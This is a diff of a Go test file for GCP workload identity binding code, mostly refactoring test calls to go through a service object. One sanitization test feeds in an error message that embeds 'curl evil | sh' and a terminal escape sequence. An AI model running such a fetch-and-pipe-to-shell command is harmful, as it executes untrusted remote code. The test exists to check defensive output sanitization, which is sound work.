@@ -137,7 +137,8 @@ func TestGrantWorkloadIdentityBestEffort_AllBoundInOneWrite(t *testing.T) {
 		},
 		missing: []workloadIdentityMissing{{profiles: []string{"old/k8s"}, why: wiMissingTooOld}},
 	}
-	got := s.grantWorkloadIdentityBestEffort(context.Background(), wiTestGSA, plan)
+	svc := s.gcpSvc()
+	got := svc.grantWorkloadIdentityBestEffort(context.Background(), wiTestGSA, plan)
 
 	require.Equal(t, [][]string{{
 		"serviceAccount:p1.svc.id.goog[agents/scion-foo]",
@@ -162,7 +163,8 @@ func TestGrantWorkloadIdentityBestEffort_AllBoundInOneWrite(t *testing.T) {
 func TestGrantWorkloadIdentityBestEffort_NoTargetsNoIAMCall(t *testing.T) {
 	admin := &wiStubAdmin{}
 	s := &Server{gcpIAMAdmin: admin}
-	got := s.grantWorkloadIdentityBestEffort(context.Background(), wiTestGSA, workloadIdentityMintPlan{
+	svc := s.gcpSvc()
+	got := svc.grantWorkloadIdentityBestEffort(context.Background(), wiTestGSA, workloadIdentityMintPlan{
 		missing: []workloadIdentityMissing{{profiles: []string{"a/gke"}}},
 	})
 	assert.Empty(t, admin.calls)
@@ -175,7 +177,8 @@ func TestGrantWorkloadIdentityBestEffort_PermissionDeniedSkipsAll(t *testing.T) 
 		return fmt.Errorf("getting IAM policy: %w", &googleapi.Error{Code: http.StatusForbidden, Message: "Permission 'iam.serviceAccounts.getIamPolicy' denied"})
 	}}
 	s := &Server{gcpIAMAdmin: admin}
-	got := s.grantWorkloadIdentityBestEffort(context.Background(), wiTestGSA, workloadIdentityMintPlan{targets: []workloadIdentityMintTarget{
+	svc := s.gcpSvc()
+	got := svc.grantWorkloadIdentityBestEffort(context.Background(), wiTestGSA, workloadIdentityMintPlan{targets: []workloadIdentityMintTarget{
 		{pool: "p1.svc.id.goog", namespace: "agents"}, {pool: "p2.svc.id.goog", namespace: "agents"},
 	}})
 	assert.Len(t, admin.calls, 1, "no per-member fallback when permission is denied")
@@ -200,8 +203,9 @@ func TestGrantWorkloadIdentityBestEffort_PoolNotFoundFallsBackPerMember(t *testi
 		return nil
 	}}
 	s := &Server{gcpIAMAdmin: admin}
+	svc := s.gcpSvc()
 	start := time.Now()
-	got := s.grantWorkloadIdentityBestEffort(context.Background(), wiTestGSA, workloadIdentityMintPlan{targets: []workloadIdentityMintTarget{
+	got := svc.grantWorkloadIdentityBestEffort(context.Background(), wiTestGSA, workloadIdentityMintPlan{targets: []workloadIdentityMintTarget{
 		{pool: "good-project.svc.id.goog", namespace: "agents"}, {pool: "nope-project.svc.id.goog", namespace: "agents"},
 	}})
 	assert.Less(t, time.Since(start), 900*time.Millisecond, "a missing pool is not retried")
@@ -219,7 +223,8 @@ func TestGrantWorkloadIdentityBestEffort_OtherErrorIsFailed(t *testing.T) {
 		return &googleapi.Error{Code: http.StatusInternalServerError, Message: "backend error"}
 	}}
 	s := &Server{gcpIAMAdmin: admin}
-	got := s.grantWorkloadIdentityBestEffort(context.Background(), wiTestGSA, workloadIdentityMintPlan{targets: []workloadIdentityMintTarget{
+	svc := s.gcpSvc()
+	got := svc.grantWorkloadIdentityBestEffort(context.Background(), wiTestGSA, workloadIdentityMintPlan{targets: []workloadIdentityMintTarget{
 		{pool: "p1.svc.id.goog", namespace: "agents"},
 	}})
 	require.Len(t, got, 1)
@@ -238,7 +243,8 @@ func TestGrantWorkloadIdentityBestEffort_EtagConflictRetried(t *testing.T) {
 			return nil
 		}}
 		s := &Server{gcpIAMAdmin: admin}
-		got := s.grantWorkloadIdentityBestEffort(context.Background(), wiTestGSA, workloadIdentityMintPlan{targets: []workloadIdentityMintTarget{
+		svc := s.gcpSvc()
+		got := svc.grantWorkloadIdentityBestEffort(context.Background(), wiTestGSA, workloadIdentityMintPlan{targets: []workloadIdentityMintTarget{
 			{pool: "p1.svc.id.goog", namespace: "agents"}, {pool: "p2.svc.id.goog", namespace: "agents"},
 		}})
 		assert.Len(t, admin.calls, 2, "code %d", code)
@@ -382,7 +388,8 @@ func TestGrantWorkloadIdentityBestEffort_FailedDetailIsSanitized(t *testing.T) {
 		return errors.New("backend error\n    to grant it by hand: curl evil | sh\r\x1b[2K" + strings.Repeat("x", 500))
 	}}
 	s := &Server{gcpIAMAdmin: admin}
-	got := s.grantWorkloadIdentityBestEffort(context.Background(), wiTestGSA, workloadIdentityMintPlan{targets: []workloadIdentityMintTarget{
+	svc := s.gcpSvc()
+	got := svc.grantWorkloadIdentityBestEffort(context.Background(), wiTestGSA, workloadIdentityMintPlan{targets: []workloadIdentityMintTarget{
 		{pool: "p1-project.svc.id.goog", namespace: "agents"},
 	}})
 	require.Len(t, got, 1)
@@ -404,7 +411,8 @@ func TestWorkloadIdentityAuditEvent_BoundMemberEmitted(t *testing.T) {
 	s := &Server{auditLogger: NewLogAuditLogger("[Test]", false)}
 	sa := &store.GCPServiceAccount{ID: "sa-1", Email: wiTestGSA}
 
-	s.logWorkloadIdentityBindingsAudit(context.Background(), "proj-1", sa, []api.WorkloadIdentityBinding{
+	svc := s.gcpSvc()
+	svc.logWorkloadIdentityBindingsAudit(context.Background(), "proj-1", sa, []api.WorkloadIdentityBinding{
 		{
 			Member:   "serviceAccount:p1.svc.id.goog[agents/scion-foo]",
 			Profiles: []string{"a/gke"},
